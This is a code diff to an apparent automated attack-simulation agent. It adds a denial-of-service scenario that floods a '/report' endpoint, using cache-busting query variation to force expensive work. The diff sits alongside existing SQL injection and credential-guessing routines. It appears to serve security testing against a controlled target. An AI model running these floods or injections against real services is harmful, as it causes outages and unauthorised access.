@@ -9,7 +9,7 @@ import time
 import httpx
 
 from ..schemas import AttackPlan, AttackType, AttemptResult, ExecutionResult
-from ..target_facts import SECRET_PRODUCT
+from ..target_facts import DDOS_BURST_SIZE, DDOS_OVERWHELM_THRESHOLD, SECRET_PRODUCT
 
 # A fixed test suite covering several SQL injection techniques. The last two are bypass
 # variants: a boolean chain with no comment marker, and the same chain obfuscated with inline
@@ -30,6 +30,11 @@ SQLI_SEARCH_PAYLOADS = [
 ]
 
 WRONG_PASSWORD = "not-the-password-42"
+
+# DDoS scenario: the report endpoint is flooded twice. The first burst repeats one query, which a
+# cache can absorb; the second varies the query every time to bust the cache and still force the
+# expensive work. A burst overwhelms the server when it computes more than the safe threshold.
+DDOS_ENDPOINT = "/report"
 
 # Credential-guessing scenario: a short wordlist whose last entry is the weak account's password.
 BRUTE_FORCE_USERNAME = "operator"
@@ -55,6 +60,8 @@ class ExecutorAgent:
             attempts = self._sql_injection(plan.target_endpoint)
         elif plan.attack_type == AttackType.BRUTE_FORCE:
             attempts = self._brute_force()
+        elif plan.attack_type == AttackType.DDOS:
+            attempts = self._ddos()
         else:
             raise NotImplementedError(f"Executor does not yet support {plan.attack_type.value}")
         return ExecutionResult(
@@ -108,6 +115,35 @@ class ExecutorAgent:
                 break
         return attempts
 
+    def _ddos(self) -> list[AttemptResult]:
+        return [
+            self._flood("identical flood", ["flood"] * DDOS_BURST_SIZE),
+            self._flood("cache-busting flood", [f"flood-{i}" for i in range(DDOS_BURST_SIZE)]),
+        ]
+
+    def _flood(self, label: str, queries: list[str]) -> AttemptResult:
+        started = time.perf_counter()
+        computed = cached = throttled = 0
+        last_status: int | None = None
+        for query in queries:
+            response = self.client.get(DDOS_ENDPOINT, params={"q": query})
+            last_status = response.status_code
+            body = _json(response)
+            if response.status_code == 429 or body.get("blocked"):
+                throttled += 1
+            elif body.get("computed"):
+                computed += 1
+            elif body.get("cached"):
+                cached += 1
+        overwhelmed = computed > DDOS_OVERWHELM_THRESHOLD
+        return AttemptResult(
+            payload=f"{label}: {len(queries)} requests to {DDOS_ENDPOINT}",
+            status_code=last_status,
+            succeeded=overwhelmed,
+            evidence=_ddos_evidence(overwhelmed, computed, cached, throttled),
+            latency_ms=(time.perf_counter() - started) * 1000,
+        )
+
     def _inject_search(self, path: str, payload: str) -> AttemptResult:
         started = time.perf_counter()
         response = self.client.get(path, params={"q": payload})
@@ -153,3 +189,10 @@ def _brute_force_evidence(found: bool, body: dict) -> str:
     if body.get("blocked"):
         return f"request blocked by {body['blocked']}"
     return "credentials rejected"
+
+
+def _ddos_evidence(overwhelmed: bool, computed: int, cached: int, throttled: int) -> str:
+    detail = f"{computed} served expensively, {cached} cached, {throttled} throttled"
+    if overwhelmed:
+        return f"server overwhelmed: {detail}"
+    return f"flood absorbed: {detail}"
